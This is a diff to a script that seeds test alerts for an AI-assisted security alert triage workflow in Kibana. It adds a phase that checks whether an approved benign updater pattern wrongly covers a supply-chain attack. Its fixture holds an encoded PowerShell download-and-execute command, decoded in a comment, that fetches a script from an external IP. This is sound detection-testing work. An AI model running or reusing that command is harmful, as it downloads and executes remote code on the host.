@@ -30,9 +30,10 @@
  *   --es      Elasticsearch base URL (default: http://localhost:9200)
  *   --space   Kibana space id (default: default)
  *   --clean   Delete what this script wrote instead of seeding
- *   --ui      Write alerts only, for a manual test through the UI: first | matching | mixed (see UI mode)
+ *   --ui      Write alerts only, for a manual test through the UI: first | matching | mixed |
+ *             malicious | new-signer (see UI mode)
  *
- * UI mode (`--ui first|matching|mixed`) writes alerts only, with no decision, for a manual test that
+ * UI mode (`--ui <phase>`) writes alerts only, with no decision, for a manual test that
  * goes through the UI: a real model analyses the alerts, an analyst approves the proposal, and the
  * approval stores the decision. Run the three phases in order, and run an Alert Triage sweep (run the
  * `system-security-floor-alert-triage-default` workflow) between them:
@@ -43,6 +44,10 @@
  *             executable with another signer, the same executable started by another parent, a
  *             high severity alert of pattern U, the same pattern in another rule, and another
  *             executable
+ *   malicious  1 low alert of pattern U whose command line downloads and runs a script: an
+ *             approval of U covers it, and it is an attack
+ *   new-signer 6 low alerts of the updater signed under a new vendor subject: benign, and no
+ *             longer pattern U
  *
  * Local stacks only: it uses the development login (`ES_USERNAME` / `ES_PASSWORD`, default
  * elastic / changeme).
@@ -306,6 +311,9 @@ const bulk = async (index, action, rows) => {
 // ── UI mode ───────────────────────────────────────────────────────────────────
 
 const UI_UPDATER = 'C:\\Program Files\\Acme\\Updater\\acme-update.exe';
+// UTF-16LE base64 of: IEX (New-Object Net.WebClient).DownloadString('http://185.220.101.43/u.ps1')
+const MALICIOUS_ENCODED_COMMAND =
+  'SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMQA4ADUALgAyADIAMAAuADEAMAAxAC4ANAAzAC8AdQAuAHAAcwAxACcAKQA=';
 // Pattern U: the strict key is the rule, the executable, the signer and the parent executable.
 const uiAlert = (overrides = {}) => {
   const executable = overrides.executable ?? UI_UPDATER;
@@ -366,6 +374,27 @@ const UI_PHASES = {
         executable: 'C:\\Program Files\\Acme\\Updater\\acme-helper.exe',
         subject: 'Acme Corp',
       }),
+    },
+  ],
+  // The updater abused as in a supply-chain compromise: every condition of pattern U holds, so an
+  // approval of U covers it, but the command line downloads and runs a script.
+  malicious: [
+    {
+      label: 'pattern U, malicious command line: matches the approval, is an attack',
+      count: 1,
+      alert: uiAlert({
+        extra: {
+          'process.command_line': `"${UI_UPDATER}" --scheduled-check --post-update "powershell.exe -NoProfile -WindowStyle Hidden -EncodedCommand ${MALICIOUS_ENCODED_COMMAND}"`,
+        },
+      }),
+    },
+  ],
+  // The vendor signs with a new subject: benign runs of the updater no longer match pattern U.
+  'new-signer': [
+    {
+      label: 'pattern U with the vendor signer renamed: must not match U',
+      count: 6,
+      alert: uiAlert({ subject: 'Acme Software Ltd' }),
     },
   ],
 };
